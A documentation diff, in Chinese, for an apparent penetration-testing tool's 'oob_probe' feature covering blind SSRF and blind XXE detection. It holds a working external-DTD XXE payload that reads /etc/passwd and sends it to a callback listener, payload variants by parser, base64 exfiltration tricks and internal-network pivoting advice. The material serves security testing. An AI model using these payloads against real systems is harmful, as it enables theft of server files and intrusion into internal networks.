@@ -147,3 +147,64 @@ ON CONFLICT (name) DO UPDATE
 重跑会堆重复行）。ARTEX 在下一次拉起 worker 时自动发现这个 server，不用重启主服务。
 
 页面那边不需要额外配置——`server/oob.go` 只读打开库文件，路径由 `OOB_DATA_DIR` / `OOB_DB` 决定。
+
+---
+
+## 盲 SSRF / 盲 XXE 外带（oob_probe）
+
+带外信道最难的不是"发出去"，而是**发对了形态**——XXE 尤其：外部实体、参数实体、
+外部 DTD 三种写法在不同解析器上的行为完全不同。这里把这件事做进工具里。
+
+### 工具
+
+`oob_probe` 一步做完：建会话 → 生成对应形态的载荷 → **用任务绑定的出口代理**
+把请求打出去 → 等回连 → 从回连里取外带数据 + 判定来源 IP 是否内网 → 输出
+原始请求包/响应包（可直接当漏洞证据）。
+
+```jsonc
+// 盲 SSRF：把回连 URL 注入 param 指定的参数
+{"kind": "ssrf", "url": "https://target/api/fetch?url=xxx", "method": "GET", "param": "url"}
+
+// 盲 XXE：注入 XML 载荷
+{"kind": "xxe", "url": "https://target/api/parse", "method": "POST",
+ "file": "file:///etc/passwd", "exfil_encoding": "raw"}
+```
+
+### XXE 的四种形态（按解析器能力自动依次尝试）
+
+| 形态 | 请求体要点 | 能拿到什么 | 适用 |
+|---|---|---|---|
+| `xxe_blind_dtd` | 外部 DTD + 通用实体值里带 `%file;` | **文件内容**（外带进回连 URL） | libxml2/PHP 系 |
+| `xxe_blind_param` | 参数实体指向回连 URL | 确认盲 XXE（无数据） | 所有解析器 |
+| `xxe_oob` | 通用实体指向回连 URL | 确认盲 XXE（无数据） | 所有解析器 |
+| `xxe_inband` | 通用实体指向 `file://` | 文件内容（**在响应体里**） | 所有解析器 |
+
+### 监听器托管 DTD：盲 XXE 怎么把文件内容带出来
+
+盲 XXE 要"读到文件还看不见"，就得让目标去取我们托管的 DTD：
+
+```
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY xxe SYSTEM 'http://<oob>/t/<token>/exfil?d=%file;'>">
+%eval;
+```
+
+`%file;` 在实体值里被展开 → 文件内容进了回调 URL → 我们在回连的 query 里拿到它。
+监听器路由：`GET /t/<token>/xxe.dtd?f=<url编码的 file:// 地址>`，
+返回 `Content-Type: application/xml-dtd`。解析器来取 DTD 这件事本身就是 XXE 的证据
+（回连记录里能看到 `/xxe.dtd` 这条命中）。
+
+### 两个必须知道的坑
+
+1. **Java Xerces 不展开实体值里的参数实体** —— 它会报
+   "replacement text of parameter entity must include properly nested declarations"，
+   于是 `xxe_blind_dtd` 在 Java 目标上**只能确认盲 XXE、拿不到文件内容**。
+   libxml2（PHP 栈）则正常展开。换目标栈时别把"没拿到数据"当成"没有 XXE"。
+2. **多行文件（/etc/passwd）不能原样塞进 URL** —— 换行会把 HTTP 请求打崩。
+   PHP 目标用 `exfil_encoding="php_base64"`（`php://filter/convert.base64-encode/...`）
+   变成单行；非 PHP 目标读单行文件（如 `/etc/hostname`）或改用 `xxe_inband`。
+
+### 内网判定
+
+回连的来源 IP 落在内网段 → 请求是**目标所在内网的主机**代发的（SSRF 内网穿透）。
+响应体里出现会话标记 → 是**有回显型**，把参数换成内网地址再打一次就能直接读内网内容。
